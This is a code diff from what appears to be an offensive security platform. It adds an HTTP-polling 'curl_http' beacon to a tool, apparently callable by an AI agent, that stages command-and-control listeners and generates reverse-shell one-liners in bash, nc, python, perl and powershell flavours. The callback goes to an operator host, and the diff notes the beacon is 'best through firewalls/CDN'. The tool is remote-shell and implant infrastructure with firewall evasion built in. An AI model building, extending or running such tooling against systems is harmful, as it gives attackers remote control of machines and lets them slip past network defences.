@@ -72,7 +72,7 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 			"name":          strParam("optional listener name (default: auto-generated)"),
 			"port":          map[string]any{"type": "integer", "description": "optional port in 4441-4450; auto-picked when empty"},
 			"callback_host": strParam("host the target dials back to (ARTEX server's public IP/hostname); REQUIRED for remote targets, omit for localhost"),
-			"kind":          strParam("one-liner flavor: bash|nc|nc_mkfifo|python|perl|powershell (default bash)"),
+			"kind":          strParam("one-liner flavor: bash|nc|nc_mkfifo|python|perl|powershell|curl_http (default bash; curl_http opens an HTTP polling listener — best through firewalls/CDN)"),
 		}),
 		func(ctx context.Context, in json.RawMessage) (actool.Result, error) {
 			m := s.m.C2()
@@ -91,7 +91,11 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 				kind = string(c2.OnelinerBash)
 			}
 			if !c2.IsValidOnelinerKind(kind) {
-				return actool.Errorf("unsupported kind (use bash|nc|nc_mkfifo|python|perl|powershell)"), nil
+				return actool.Errorf("unsupported kind (use bash|nc|nc_mkfifo|python|perl|powershell|curl_http)"), nil
+			}
+			listenerType := string(c2.ListenerTypeTCPReverse)
+			if c2.OnelinerKind(kind) == c2.OnelinerCurl {
+				listenerType = string(c2.ListenerTypeHTTPBeacon)
 			}
 			port := a.Port
 			if port == 0 {
@@ -107,7 +111,7 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 			}
 			created, err := m.CreateListener(c2.CreateListenerInput{
 				Name:         name,
-				Type:         string(c2.ListenerTypeTCPReverse),
+				Type:         listenerType,
 				BindPort:     port,
 				CallbackHost: strings.TrimSpace(a.CallbackHost),
 			})
@@ -122,7 +126,12 @@ func (s *Server) toolC2Stage() actool.CoreTool {
 			if host == "" {
 				host = "127.0.0.1"
 			}
-			oneliner, err := c2.GenerateOneliner(c2.OnelinerInput{Kind: c2.OnelinerKind(kind), Host: host, Port: port})
+			oli := c2.OnelinerInput{Kind: c2.OnelinerKind(kind), Host: host, Port: port}
+			if c2.OnelinerKind(kind) == c2.OnelinerCurl {
+				oli.HTTPBaseURL = fmt.Sprintf("http://%s:%d", host, port)
+				oli.ImplantToken = created.ImplantToken
+			}
+			oneliner, err := c2.GenerateOneliner(oli)
 			if err != nil {
 				return actool.Errorf("generate oneliner: " + err.Error()), nil
 			}
